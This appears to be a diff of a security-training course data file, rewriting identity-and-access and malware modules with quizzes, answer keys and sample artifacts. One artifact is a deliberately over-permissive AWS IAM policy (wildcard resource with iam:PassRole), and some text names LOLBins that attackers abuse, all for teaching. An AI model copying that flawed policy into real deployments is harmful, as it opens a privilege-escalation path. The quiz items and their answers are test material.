+      { q: "The access log shows 'GET /admin/export?uid=337' returning another org's data to a valid session. Which change actually closes the IDOR?", o: ["Validate that uid parses as an integer before querying", "Scope the query by the authenticated user's org inside the database call itself", "Switch the export endpoint from GET to POST", "Return 404 for every /admin/export request from non-admins"], a: 1, why: "Only server-side scoping changes what the query can return; type validation, verbs and blanket 404s do not fix authorization." },
+      { q: "After enabling SameSite=Lax, CSRF reports stop, but a partner embedding your dashboard in an iframe breaks. Why?", o: ["Lax blocks all cross-site iframe loads at the network layer", "Cookies are not sent on cross-site iframe/subresource requests under Lax, so the dashboard loads unauthenticated — use SameSite=None; Secure plus CSRF tokens", "iframes strip Set-Cookie headers from every response", "Lax requires HSTS on the embedding parent page"], a: 1, why: "Lax only sends cookies on top-level safe navigations; embedded frames need None; Secure — which reopens CSRF, so tokens must return." },
+      { q: "A pentester shows that your OAuth authorization endpoint accepts any redirect_uri and tokens end up on attacker-controlled domains. The fix?", o: ["Hash the redirect_uri parameter before redirecting", "Strictly allowlist exact, pre-registered redirect_uri values per client", "Require a state parameter to match on callback", "Migrate the flow from authorization code to implicit"], a: 1, why: "Exact-match allowlists stop token theft via open redirects; state protects against CSRF in the flow, and implicit is deprecated, not safer." },
     ],
   },
-  /* ---------------- Module 7 ---------------- */
+
+  /* ---------------- iam ---------------- */
   {
-    id: "iam", title: "Identity & Access Management", icon: "🪪", tags: "mfa sso oauth oidc saml rbac least privilege lifecycle",
-    blurb: "Identity is the new perimeter: MFA, federation, OAuth/OIDC/SAML, least privilege and the account lifecycle.",
+    id: "iam", title: "Identity & Access Management", code: "IAM",
+    skill: "Read a token, IAM policy or MFA coverage export and name the weakest identity control, how it is exploited, and the control that closes it.",
+    blurb: "MFA, federation, least privilege and the account lifecycle that keeps grants honest.",
+    tags: "mfa totp fido2 passkey phishing resistant saml oauth oidc jwt rbac least privilege access review joiner mover leaver scim provisioning",
     subs: [
-      {
-        id: "mfa", title: "Passwords, MFA & Phishing Resistance", mins: 7,
-        content: `
-<p>Passwords fail three ways: reused (credential stuffing), weak (brute/dictionary), phished. NIST 800-63B guidance: length over complexity, no forced periodic rotation without evidence of compromise, check against breach lists, allow password managers.</p>
-<p><strong>MFA</strong> strength ladder:</p>
-<ul>
-<li><strong>OTP via SMS</strong> — better than nothing; vulnerable to SIM-swap and SS7 attacks.</li>
-<li><strong>Authenticator app TOTP</strong> (Google Authenticator style) — offline, phishing-resistant-ish (codes work on any fake site the user pastes them into).</li>
-<li><strong>Push approval</strong> — convenient, but subject to <em>push bombing</em> (spam until the user accepts).</li>
-<li><strong>FIDO2 / WebAuthn / passkeys</strong> — the gold standard: public-key challenge bound to the real origin. A fake site on a different domain simply cannot complete the ceremony — <strong>phishing-resistant by design</strong>.</li>
-</ul>
-<div class="keypoint">SIM-swaps defeat SMS MFA: attackers port your number via social engineering at the carrier, then receive your codes. High-value accounts (email first — it resets everything else) should be on passkeys or app-based TOTP, never SMS.</div>
-<div class="warstory">The 2022 Uber breach: a contractor's credentials were bought on the dark web; SMS MFA was defeated by push fatigue; then the attacker used MFA-fatigue plus social engineering of an IT help desk. Password + SMS = an afternoon's work for a motivated crew.</div>`,
-        recall: "Length > complexity; no blind rotation. Ladder: SMS < TOTP < push < FIDO2/passkeys (phishing-resistant: origin-bound public keys). SIM-swap kills SMS. Protect email first.",
-        quiz: [
-          { q: "Why are FIDO2 passkeys considered phishing-resistant?", o: ["They're longer than passwords", "The cryptographic challenge is bound to the legitimate site's origin — fake sites can't complete it", "They expire daily", "They use SMS fallback"], a: 1, why: "WebAuthn signs an origin-bound challenge; a lookalike domain gets a signature useless to it. The attack fails structurally, not behaviorally." },
-          { q: "SIM-swap attacks primarily defeat which MFA method?", o: ["Hardware security keys", "Authenticator apps", "SMS one-time codes", "Biometrics"], a: 2, why: "Porting the victim's phone number redirects SMS codes to the attacker." },
-          { q: "Modern NIST guidance on password rotation is…", o: ["Change every 30 days always", "Don't force periodic rotation without evidence of compromise; prioritize length and breach screening", "Use four random words minimum daily", "Rotate only admin accounts"], a: 1, why: "Forced rotation drives weak incremental patterns (Winter2023!) without improving security; screening against breach corpora matters more." },
-        ],
+
+    {
+      id: "mfa", title: "Passwords, MFA & phishing resistance", mins: 6,
+      intro: `<p>Modern password guidance (NIST 800-63B) is length plus breach screening, not composition theater. MFA multiplies attack cost, but factor types differ sharply: SMS and push can be relayed or fatigued; FIDO2/WebAuthn binds the ceremony to the origin and is phishing-resistant in practice.</p>`,
+      artifact: {
+        caption: "AD password policy + MFA coverage export",
+        type: "table",
+        body: `# Get-ADDefaultDomainPasswordPolicy (excerpt)\nMinPasswordLength      : 8\nPasswordHistoryCount   : 24\nComplexityEnabled      : True\nLockoutThreshold       : 10\nLockoutDuration        : 00:05:00\n\n# mfa-coverage.csv\nupn,factor,registered\na.nunes@corp.io,TOTP,yes\nm.okafor@corp.io,<span class="err">SMS,yes</span>\ns.patel@corp.io,FIDO2,yes\n<span class="err">r.diaz@corp.io,(none),no</span>`,
+        notes: `<p><span class="an">Read</span>A 5-minute lockout window makes spraying slow, not impossible — 9 guesses per account per window across thousands of accounts still lands. Coverage is the real gap: <strong>r.diaz has no second factor at all</strong>, and SMS for m.okafor is the weakest enrolled type.</p>`,
       },
-      {
-        id: "federation", title: "SSO & Federation: SAML, OAuth, OIDC", mins: 8, tag: "Interview heavy",
-        content: `
-<p><strong>SSO</strong> = authenticate once, access many apps. <strong>Federation</strong> = trust between an <strong>IdP</strong> (Identity Provider — Okta, Entra ID) and <strong>SPs/RPs</strong> (apps).</p>
-<ul>
-<li><strong>SAML 2.0</strong> — XML assertions, browser-redirect flows, enterprise web apps. The IdP signs an assertion; the SP trusts it.</li>
-<li><strong>OAuth 2.0</strong> — <em>authorization</em> framework: delegate access without sharing passwords ('Sign in with X' letting an app read your photos). Flows: the modern one is <strong>Authorization Code + PKCE</strong>; the <em>implicit flow is deprecated</em> (tokens in URL fragments).</li>
-<li><strong>OIDC</strong> (OpenID Connect) — an identity layer on OAuth: adds <code>id_token</code> (a signed JWT) so apps know <em>who</em> logged in, not just what they may access.</li>
-</ul>
-<p>Mnemonic: OAuth = <em>what may this app do</em> (authorization). OIDC = <em>who is this user</em> (authentication). SAML = the XML enterprise elder doing both for web SSO.</p>
-<p>Attack surface: <strong>token theft</strong> (localStorage XSS stealing JWTs), <strong>redirect_uri manipulation</strong> (codes sent to attacker domains), <strong>JWT pitfalls</strong> (accepting <code>alg:none</code>, not validating signature/expiry), <strong>OAuth confusion attacks</strong>, and the catastrophic blast radius of <strong>IdP compromise</strong> — one Okta admin account = every downstream app.</p>
-<div class="keypoint">JWT anatomy: header.payload.signature, base64url — the payload is <em>readable, not encrypted</em>. Never put secrets in a JWT. Always validate signature, <code>exp</code>, <code>iss</code>, <code>aud</code>; the <code>alg:none</code> acceptance bug still ships in 2026.</div>
-<div class="warstory">Scattererd Okta-style supply-chain compromises show the pattern: compromise one IdP, pivot to every federated SaaS via forged/trusted assertions. MFA at the IdP and phishing-resistant admin auth are the controls that matter most.</div>`,
-        recall: "OAuth = authorization (code+PKCE; implicit dead). OIDC = authentication (id_token JWT on top of OAuth). SAML = XML enterprise SSO. JWT payload = readable, validate sig/exp/iss/aud. IdP = single crown jewel.",
-        quiz: [
-          { q: "An app wants to verify WHO logged in. Which protocol adds that to OAuth 2.0?", o: ["SAML", "OpenID Connect", "SCIM", "Kerberos"], a: 1, why: "OIDC layers authentication (id_token) onto OAuth's authorization. OAuth alone answers 'what can the app access', not 'who is the user'." },
-          { q: "The recommended OAuth flow for public/mobile clients today is…", o: ["Implicit flow", "Resource owner password flow", "Authorization Code with PKCE", "Client credentials for users"], a: 2, why: "PKCE protects the code exchange for clients that can't hold secrets; implicit leaks tokens in URL fragments and is deprecated." },
-          { q: "The JWT payload section is…", o: ["Encrypted and secret", "Base64url-encoded and readable by anyone holding the token", "A password hash", "Always opaque"], a: 1, why: "JWS tokens are signed, not encrypted — anyone with the token can read claims. Confidentiality needs JWE or minimizing claims." },
-        ],
+      recall: `Length and breach screening beat composition rules. MFA quality: FIDO2/passkeys &gt; TOTP &gt; push (fatigable) &gt; SMS. Unenrolled accounts are the phish that succeeds.`,
+      quiz: [
+        { q: "After a successful credential phish, which account in the artifact gives the attacker the cleanest path?", o: ["a.nunes — TOTP codes rotate every 30 seconds", "r.diaz — no MFA is enrolled, so the phished password is sufficient", "s.patel — FIDO2 requires possession of the registered key", "m.okafor — SMS codes are sometimes delayed by carriers"], a: 1, why: "No second factor means single-factor compromise. TOTP can be phished in real time but at least gates; FIDO2 gates hardest." },
+        { q: "Why is FIDO2 called phishing-resistant while TOTP is not?", o: ["FIDO2 keys are hardware and therefore impossible to clone", "FIDO2 signs a challenge bound to the origin's RP ID, so a fake site's ceremony cannot be replayed to the real one", "TOTP seeds expire every 90 days by policy", "FIDO2 disables password authentication entirely at the IdP"], a: 1, why: "The signature is origin-bound, so credential material harvested on a lookalike domain is worthless there — TOTP codes, by contrast, can be relayed live." },
+        { q: "A user reports three unexplained MFA push prompts at 03:00, then approves the fourth to stop the noise. What is this, and the right fix?", o: ["A service account retry loop — throttle the VPN gateway", "Push bombing / MFA fatigue — fix with number matching or passkeys, reset the session, and investigate the login", "A broken push provider — re-enroll the user in SMS", "Credential spraying — raise the lockout threshold to 20"], a: 1, why: "Approval-spam wears the user down; number matching or phishing-resistant factors kill the technique, and the approved login needs review." },
+      ],
+    },
+
+    {
+      id: "federation", title: "SSO & federation: SAML, OAuth, OIDC", mins: 7,
+      intro: `<p>OAuth 2.0 is delegated authorization (access tokens); OIDC layers identity on top (ID tokens); SAML is the XML predecessor doing the same job. The security work is validation: signature, issuer, audience, expiry — every field, on every request, server-side.</p>`,
+      artifact: {
+        caption: "decoded OIDC ID token (payload)",
+        type: "code",
+        body: `# id_token issued by idp.corp.io to client app-portal (RS256)\n{\n  "iss": "https://idp.corp.io",\n  "sub": "9f2c1a7e",\n  <span class="hl">"aud": "app-portal",</span>\n  "exp": 1766610000,\n  "iat": 1766606400,\n  "email": "m.okafor@corp.io",\n  "groups": ["finance", "vpn-users"]\n}\n\n# checks that must run server-side on every request\nverify_rs256_sig(token, idp_jwks) &amp;&amp; iss == "https://idp.corp.io"\n&amp;&amp; aud == "app-portal" &amp;&amp; now &lt; exp`,
+        notes: `<p><span class="an">Read</span><code>aud</code> scopes a token to one client — a token minted for <code>app-portal</code> must be rejected by any other service even with a valid signature. <code>groups</code> drives authorization; trusting such claims from an unverified issuer is how privilege walks in.</p>`,
       },
-      {
-        id: "leastpriv", title: "RBAC, Least Privilege & Access Reviews", mins: 6,
-        content: `
-<p><strong>Least privilege</strong>: every identity gets the minimum access for its current task — no more. <strong>Need to know</strong> narrows it further by data sensitivity.</p>
-<p><strong>RBAC</strong> maps permissions → roles → users. Scales far better than per-user ACLs. Its disease is <strong>role explosion</strong> (hundreds of near-duplicate roles) and <strong>privilege creep</strong> — access accumulating across job changes. <strong>ABAC</strong> (attribute-based: department, device posture, time, location) and modern <strong>policy engines</strong> (OPA, Cedar) handle dynamism RBAC can't.</p>
-<p><strong>Dual control / separation of duties</strong>: sensitive actions (payments, prod deploys, key ceremonies) need two people or two roles. <strong>Just-in-time (JIT) access</strong>: standing admin rights become temporary, approved, auto-expiring elevation — 'zero standing privileges' is where mature orgs are heading.</p>
-<div class="keypoint"><strong>Access reviews</strong> (recertification) are the control auditors always ask for: every quarter, managers confirm or revoke each report's access. Without them, creep compounds until 'everyone has everything' — and your RBAC model is fiction.</div>
-<div class="warstory">A departing engineer retained production database access for 14 months post-transfer. No breach occurred — but the audit finding wrote itself: no access review process, no lifecycle tie between HR events and IAM. Least privilege is a process, not a setup task.</div>`,
-        recall: "Least privilege = minimum access, need-to-know. RBAC: roles scale, beware creep & role explosion. ABAC = attributes. JIT elevation > standing admin. Quarterly access reviews or creep wins.",
-        quiz: [
-          { q: "Privilege creep is best countered by…", o: ["Stronger passwords", "Periodic access reviews and lifecycle-triggered revocation", "More MFA", "Longer session timeouts"], a: 1, why: "Creep is accumulation over time; only scheduled recertification and HR-event-driven deprovisioning reverse it." },
-          { q: "Just-in-time access means…", o: ["Logging in faster", "Time-bound, approved elevation replacing standing privileged accounts", "SSO everywhere", "Rotating passwords hourly"], a: 1, why: "JIT grants admin for a task window then auto-expires — shrinking the window an attacker can abuse standing rights." },
-          { q: "Separation of duties requires that…", o: ["All admins share one account", "No single individual controls all stages of a sensitive process", "Access is revoked daily", "Roles never change"], a: 1, why: "Splitting request/approve or develop/deploy across people prevents unilateral fraud or sabotage." },
-        ],
+      diagram: { title: "OIDC authorization code flow", svg: `<svg viewBox="0 0 720 180" xmlns="http://www.w3.org/2000/svg"><rect x="20" y="40" width="120" height="44" fill="none" stroke="hsl(217 32% 30%)"/><text x="80" y="67" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">browser</text><line x1="140" y1="62" x2="220" y2="62" stroke="hsl(217 32% 30%)"/><polygon points="220,62 210,57 210,67" fill="hsl(217 32% 30%)"/><rect x="220" y="40" width="150" height="44" fill="none" stroke="hsl(217 32% 30%)"/><text x="295" y="67" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">RP app-portal</text><line x1="370" y1="62" x2="460" y2="62" stroke="hsl(217 32% 30%)"/><polygon points="460,62 450,57 450,67" fill="hsl(217 32% 30%)"/><text x="415" y="52" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">redirect + client_id</text><rect x="460" y="40" width="150" height="44" fill="none" stroke="hsl(142 76% 36%)"/><text x="535" y="67" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">IdP idp.corp.io</text><line x1="535" y1="84" x2="535" y2="130" stroke="hsl(217 32% 30%)"/><line x1="535" y1="130" x2="300" y2="130" stroke="hsl(217 32% 30%)"/><polygon points="300,130 310,125 310,135" fill="hsl(217 32% 30%)"/><text x="420" y="124" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">code -&gt; token exchange</text><text x="420" y="155" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">id_token (JWT, RS256)</text></svg>` },
+      recall: `OAuth = delegated authorization; OIDC = identity on top; SAML = XML predecessor. Validate signature, issuer, audience and expiry server-side on every request — no field is optional.`,
+      quiz: [
+        { q: "Your API receives an ID token whose signature verifies, but iss is https://auth.legacy.corp.io while you configured https://idp.corp.io. Correct handling?", o: ["Accept it — the valid signature is what proves authenticity", "Reject it — the issuer must match the configured IdP exactly, not merely any signer you happen to trust", "Accept after checking exp, since iss is informational", "Downgrade the resulting session to read-only until verified"], a: 1, why: "Audience and issuer are the token's routing labels; a valid signature from the wrong issuer is a token you were never meant to accept." },
+        { q: "Product asks whether to use OAuth 2.0 or OIDC for 'sign in with corporate SSO'. Correct framing?", o: ["OAuth 2.0 — access tokens are the identity credential", "OIDC — you need authentication; OAuth 2.0 alone authorizes API access and proves nothing about who the user is", "SAML, because OAuth is deprecated for new builds", "Either — the two token types are interchangeable"], a: 1, why: "Login is authentication, which is OIDC's ID token; OAuth access tokens authorize scope against APIs and are not proof of user identity." },
+        { q: "In the artifact, exp minus iat is 3600 seconds. What is correct handling when the token expires?", o: ["Extend exp client-side — expiry is advisory for good UX", "Require re-authentication or a proper refresh flow; never extend or re-sign tokens in the application", "Cache the token and keep accepting it for another grace hour", "Switch the signing algorithm to HS256 so validity can be lengthened"], a: 1, why: "Lifetime is enforced at validation time; apps either exchange a refresh token or send the user back to the IdP." },
+      ],
+    },
+
+    {
+      id: "leastpriv", title: "RBAC, least privilege & access reviews", mins: 6,
+      intro: `<p>Least privilege means every identity holds the minimum permissions for its current task — and nothing accumulates after the task ends. RBAC groups permissions into roles; access reviews are the enforcement mechanism that removes grants which outlived their purpose.</p>`,
+      artifact: {
+        caption: "aws iam get-role-policy ci-deploy (excerpt)",
+        type: "policy",
+        body: `{\n  "Version": "2012-10-17",\n  "Statement": [{\n    "Effect": "Allow",\n    "Action": [\n      "s3:GetObject", "s3:PutObject",\n      <span class="err">"s3:DeleteObject", "iam:PassRole", "iam:CreateRole"</span>\n    ],\n    "Resource": [\n      "arn:aws:s3:::ci-artifacts/*",\n      <span class="hl">"*"</span>\n    ]\n  }]\n}`,
+        notes: `<p><span class="an">Read</span>A CI deploy role needs get/put on one bucket. It can instead <strong>delete objects anywhere</strong> and pass or create IAM roles — <code>iam:PassRole</code> with a wildcard resource is privilege escalation in one API call. The trailing <code>"*"</code> resource makes the s3 scoping decorative.</p>`,
       },
-      {
-        id: "lifecycle", title: "Account Lifecycle & Provisioning", mins: 6,
-        content: `
-<p>Identity has a life: <strong>joiner → mover → leaver</strong>. Most incidents in IAM are lifecycle bugs, not crypto bugs:</p>
-<ul>
-<li><strong>Joiner</strong>: provisioning from HR source-of-truth (SCIM automates it to SaaS apps), default least-privilege entitlements, no shared accounts.</li>
-<li><strong>Mover</strong>: role change must <em>revoke</em> old access, not just add new — the step every org forgets.</li>
-<li><strong>Leaver</strong>: same-day deprovisioning, token/refresh-token invalidation, session revocation, device wipe, mailbox delegation audit.</li>
-</ul>
-<p><strong>Orphaned accounts</strong> (owner gone, account alive) are a standing backdoor and a top audit finding. <strong>Service accounts and API keys</strong> are the worst offenders: no owner, no expiry, in a git repo somewhere. Fix: named owners, rotation schedules, short-lived credentials where possible (cloud IAM roles instead of static keys), and vaults (HashiCorp Vault, cloud secret managers) instead of .env files.</p>
-<div class="keypoint">The single highest-value habit: tie every identity action to an HR event. Contract ends → ticket fires → access dies. Manual deprovisioning 'when someone remembers' is how former employees keep VPN access for a year.</div>
-<div class="warstory">Breach forensics repeatedly find forgotten test accounts — 'testadmin/Summer2020!' — created during an old project and never decommissioned. attackers' credential-stuffing lists include them because leaked-password compilations get harvested from exactly such repos.</div>`,
-        recall: "Joiner/Mover/Leaver: provisioning, revoke-old-on-move, same-day leaver cutoff. Orphaned & service accounts = top findings. Owners + rotation + vaults. Tie identity to HR events.",
-        quiz: [
-          { q: "The most commonly forgotten lifecycle step on role change is…", o: ["Granting new access", "Revoking access that no longer applies", "Creating the account", "Enabling MFA"], a: 1, why: "Movers accumulate: new role rights get added while old ones linger — compounding least-privilege violations." },
-          { q: "Best practice for service account credentials is…", o: ["One shared admin password", "Named owner, scheduled rotation, or short-lived cloud IAM roles instead of static keys", "They never expire", "Store in a team chat"], a: 1, why: "Static, ownerless keys are how breaches persist; short-lived federated credentials remove the crown jewels from repos." },
-          { q: "An orphaned account is…", o: ["A disabled account", "An active account whose owner has left or no longer needs it", "A service account", "A guest account"], a: 1, why: "Owner gone, account alive — invisible to reviews, unmonitored for logins, ideal for attackers." },
-        ],
+      recall: `Grant by role, review on a schedule, remove on role change. Wildcards and power actions (PassRole, DeleteObject) in a CI role are escalation paths, not conveniences.`,
+      quiz: [
+        { q: "Which single removal from the artifact's policy most reduces privilege-escalation risk?", o: ["s3:GetObject — read access leaks stored data", "iam:PassRole — attaching any role to a workload grants that role's full permissions", "s3:PutObject — although writes are the role's stated purpose", "The Version field — 2012-10-17 is a legacy dialect"], a: 1, why: "PassRole lets the CI role adopt arbitrary IAM roles' permissions — a direct escalation primitive. GetObject/PutObject are the job." },
+        { q: "A quarterly review finds an engineer, transferred to engineering in December, still in finance-ro. What is this called and what closes it?", o: ["Privilege creep — revoke the stale group membership after confirming the current role", "Separation of duties — require dual approval before the next login", "A permissions boundary — attach a managed policy to cap the account", "Break-glass access — document it as an emergency path"], a: 0, why: "Rights that survive a role change are privilege creep; reviews exist precisely to revoke them. SoD and boundaries address different problems." },
+        { q: "Why does a 'read-only' role still deserve an access review?", o: ["Reads cannot be logged by CloudTrail", "Read access to secrets stores, metadata services and backups is often enough to pivot or exfiltrate", "Read-only roles cannot be assumed through federation", "CloudWatch requires write access to record read events"], a: 1, why: "Reading a secrets manager, snapshot or instance metadata is a lateral-movement jackpot; read is a scope, not a safety rating." },
+      ],
+    },
+
+    {
+      id: "lifecycle", title: "Account lifecycle & provisioning", mins: 6,
+      intro: `<p>Accounts follow joiner-mover-leaver. Provisioning should be driven from one source of truth (HR) through automated sync — SCIM, directory connectors — with de-provisioning wired to the termination event, because orphaned accounts are the control that fails silently.</p>`,
+      artifact: {
+        caption: "ldapsearch ou=people (excerpt)",
+        type: "table",
+        body: `dn: uid=j.turner,ou=people,dc=corp,dc=io\nuid: j.turner\n<span class="err">accountStatus: active</span>\nlastLogin: 2026-11-30T22:14Z   <span class="cm"># terminated 2026-11-02</span>\n\n<span class="hl">dn: uid=k.reyes,ou=people,dc=corp,dc=io\nuid: k.reyes\naccountStatus: active\nlastLogin: 2026-12-23T09:02Z\nmemberOf: cn=finance-ro,ou=groups,dc=corp,dc=io   # moved to engineering 12/01</span>`,
+        notes: `<p><span class="an">Read</span>Two lifecycle failures in four entries: j.turner is a <strong>leaver never deprovisioned</strong> — still active four weeks after termination; k.reyes is a <strong>mover</strong> whose old finance-ro membership was never reconciled.</p>`,
       },
+      diagram: { title: "Joiner, mover, leaver — where access drifts", svg: `<svg viewBox="0 0 720 180" xmlns="http://www.w3.org/2000/svg"><rect x="40" y="70" width="170" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="125" y="92" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">Joiner</text><text x="125" y="110" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">birthright roles</text><line x1="210" y1="95" x2="280" y2="95" stroke="hsl(217 32% 30%)"/><polygon points="280,95 270,90 270,100" fill="hsl(217 32% 30%)"/><rect x="280" y="70" width="170" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="365" y="92" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">Mover</text><text x="365" y="110" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">reconcile old + new</text><line x1="450" y1="95" x2="520" y2="95" stroke="hsl(217 32% 30%)"/><polygon points="520,95 510,90 510,100" fill="hsl(217 32% 30%)"/><rect x="520" y="70" width="170" height="50" fill="none" stroke="hsl(142 76% 36%)"/><text x="605" y="92" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">Leaver</text><text x="605" y="110" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">disable + revoke same day</text></svg>` },
+      recall: `Provision from one source of truth; deprovision on the termination event; reconcile access at every role change. Orphaned accounts are the finding every audit finds.`,
+      quiz: [
+        { q: "Which attribute pair in the artifact proves j.turner's account is orphaned?", o: ["uid together with accountStatus", "lastLogin of 2026-11-30 against a 2026-11-02 termination, with accountStatus still active", "The absence of memberOf — leavers must hold no groups", "The dn path ou=people, which implies current employment"], a: 1, why: "Active status plus post-termination activity is the orphan signature; group membership and dn say nothing about employment." },
+        { q: "HR feeds the IdP by weekly CSV, so leavers keep access up to six days. Which change most directly shrinks that window?", o: ["Run the same CSV import nightly instead of weekly", "Event-driven sync on HR termination events with a same-day SLA and an alert on sync failure", "Disable all accounts every Friday at close of business", "Require managers to file deprovisioning tickets within 24 hours"], a: 1, why: "Only event-driven deprovisioning removes the batch delay; nightly CSVs shrink but preserve it, and ticket-based flows depend on memory." },
+        { q: "What keeps break-glass administrator accounts from becoming the weakest link?", o: ["A single shared password stored in the team vault", "No MFA, so responders can always log in during an outage", "Monitoring, credential rotation on every use, alerting, and a test login at least annually", "Disabled by default and enabled after ticket approval"], a: 2, why: "The control set is monitoring plus rotation-on-use plus periodic testing — a disabled or unmonitored break-glass account is either an outage risk or a silent backdoor." },
+      ],
+    },
+
     ],
+
     challenge: [
-      { q: "Which factor pair is phishing-resistant MFA?", o: ["Password + SMS code", "Password + security questions", "Passkey + device PIN (FIDO2)", "Password + email code"], a: 2, why: "FIDO2 ceremonies are origin-bound; phishing domains can't obtain valid assertions. SMS and email codes relay fine to phishers." },
-      { q: "OAuth 2.0 fundamentally provides…", o: ["Authentication", "Authorization delegation without credential sharing", "Encryption", "Auditing"], a: 1, why: "OAuth lets a app act on a resource with the user's consent — authorization. OIDC layers identity on top." },
-      { q: "Accepting JWTs with alg:none indicates…", o: ["Modern best practice", "Missing signature validation — a real authentication bypass", "Strong crypto", "OIDC compliance"], a: 1, why: "The alg:none trick lets attackers forge tokens with no signature at all. Validate algorithm + signature + exp + iss + aud." },
-      { q: "Zero standing privileges means…", o: ["No admin accounts exist", "Privileged access is granted just-in-time and expires automatically", "Admins type passwords manually", "Only SSO is used"], a: 1, why: "JIT elevation shrinks the attack window that standing admin accounts leave open." },
-      { q: "On an employee's last day, which matters MOST?", o: ["Deleting their email signature", "Same-day deprovisioning incl. sessions, tokens, VPN and MFA enrollment", "Updating the org chart", "Archiving their laptop"], a: 1, why: "Live credentials after departure are a top incident vector; termination workflows must kill tokens and sessions, not just disable the badge." },
+      { q: "An auditor samples a service account: password never rotated, no MFA, interactive logon rights on 12 servers. Highest-leverage change?", o: ["Rotate the password to 40 characters on a quarterly schedule", "Convert to a workload identity (key or certificate) with scoped rights and no interactive logon", "Add the account to a privileged-access monitoring group", "Rename it so credential-spray lists miss it"], a: 1, why: "Workload identities remove the password and the interactive surface entirely; rotation and monitoring manage the risk you could have deleted." },
+      { q: "Your billing API accepts any token whose signature verifies, regardless of aud. Given the artifact claim set, what is the exploit?", ctx: `{"iss":"https://idp.corp.io","aud":"billing-api","groups":["finance-admin"]}`, o: ["Signature forgery through algorithm confusion", "A token minted for a different client — valid signature, wrong audience — is accepted, carrying its claims into your service", "Replay of expired tokens after clock drift", "A downgrade from RS256 to HS256 mid-session"], a: 1, why: "Audience validation is what stops cross-client token reuse; a validly signed token for another service is still a foreign token." },
+      { q: "An access review shows 60% of engineers in both dev-ro and dev-rw groups. Root cause and fix?", o: ["Duplicate groups — delete dev-ro entirely", "Role-design flaw: overlapping grants without separation — redesign so write implies read, then reconcile memberships", "Engineers genuinely need both — document the exception", "Migrate every resource to attribute-based access control"], a: 1, why: "Overlapping roles breed creep; fix the model (write implies read) and reconcile. Exceptions and re-platforming defer the problem." },
+      { q: "Push-fatigue attacks defeat your number-less MFA for administrators. Which factor do you standardize on?", o: ["TOTP with a 15-second refresh window", "FIDO2 security keys or platform passkeys, with number matching where push remains in use", "SMS codes to the registered phone number", "One-time codes delivered by email"], a: 1, why: "Origin-bound, unphishable factors end fatigue attacks outright; number matching is the fallback where push must stay." },
+      { q: "Post-incident review of a phishing compromise: the user had SMS MFA and the attacker relayed the code in real time. Which control would have stopped this class of attack?", o: ["A 10-minute TOTP refresh interval", "FIDO2/WebAuthn — the ceremony is bound to the legitimate origin, so a lookalike site cannot relay it", "Longer SMS codes with a 60-second expiry", "Conditional access requiring a corporate IP range"], a: 1, why: "Origin binding is the property SMS and TOTP lack; relay attacks die at FIDO2. IP conditions help but are trivially satisfied by VPN pivots." },
     ],
   },
-  /* ---------------- Module 8 ---------------- */
+
+  /* ---------------- threats ---------------- */
   {
-    id: "threats", title: "Threats, Malware & Social Engineering", icon: "😈", tags: "malware ransomware phishing ddos apt botnet social engineering",
-    blurb: "Know the enemy: malware taxonomy, ransomware economics, phishing craft, DDoS and APTs.",
+    id: "threats", title: "Threats, Malware & Social Engineering", code: "THR",
+    skill: "Classify live malware, phishing and availability events from logs and headers, and pick the response that actually changes the outcome.",
+    blurb: "Malware classes, phishing mechanics, extortion economics and availability attacks.",
+    tags: "malware trojan worm rat ransomware lolbin sysmon phishing bec spf dkim dmarc ddos syn flood amplification dos",
     subs: [
-      {
-        id: "malware", title: "Malware Taxonomy", mins: 7,
-        content: `
-<p>Know the species on sight:</p>
-<ul>
-<li><strong>Virus</strong> — attaches to files, needs a host action. <strong>Worm</strong> — self-propagates over networks ( WannaCry, Blaster).</li>
-<li><strong>Trojan</strong> — masquerades as legit software. <strong>RAT</strong> — remote access trojan: full interactive control.</li>
-<li><strong>Ransomware</strong> — encrypts + extorts (double extortion: encrypt AND leak). <strong>Infostealer</strong> — harvests credentials, cookies, crypto wallets (RedLine, Lumma) — the feeder service for most intrusions.</li>
-<li><strong>Rootkit</strong> — hides below the OS. <strong>Bootkit</strong> — infects boot chain. <strong>Fileless</strong> — lives in memory/scripts (PowerShell, WMI), leaves few artifacts.</li>
-<li><strong>Botnet</strong> — enslaved device army for DDoS/spam. <strong>Cryptominer</strong> — steals your CPU (cryptojacking). <strong>Spyware/Adware</strong> — surveillance/ad fraud.</li>
-</ul>
-<p>Anatomy of an APT intrusion: initial access (phishing, VPN, supply chain) → <strong>C2 beacon</strong> (check-in traffic) → lateral movement → privilege escalation → objective (exfil, ransom, sabotage). Each stage leaves artifacts — that's what detection hunts.</p>
-<div class="keypoint">Modern malware avoids on-disk signatures: fileless PowerShell, LOLBins (living-off-the-land — abusing legit tools like <code>certutil</code>, <code>bitsadmin</code>, <code>mshta</code>), and encrypted C2. Detection shifts to <em>behavior</em>: process ancestry, anomalous parent-child chains, beaconing periodicity.</div>
-<div class="warstory">Emotet began as a banking trojan, evolved into a malware-as-a-service botnet renting access to other gangs, and took an international law-enforcement operation (2021) to disrupt — proof that the malware ecosystem is a criminal economy with supply chains of its own.</div>`,
-        recall: "Worm = self-spreading. RAT = remote control. Ransomware = encrypt+extort (double extortion adds leaks). Infostealer feeds intrusions. Fileless/LOLBins dodge signatures → detect behavior, not files.",
-        quiz: [
-          { q: "Which malware type self-replicates across networks without user action?", o: ["Virus", "Worm", "Trojan", "Adware"], a: 1, why: "Worms exploit network services to propagate autonomously — WannaCry via SMB, SQL Slammer via UDP 1434." },
-          { q: "Double-extortion ransomware means the gang…", o: ["Charges twice", "Also exfiltrates data and threatens publication", "Encrypts twice", "Targets two companies"], a: 1, why: "Backups neutralize encryption, so modern gangs steal data first and threaten to leak it — pressure beyond restore." },
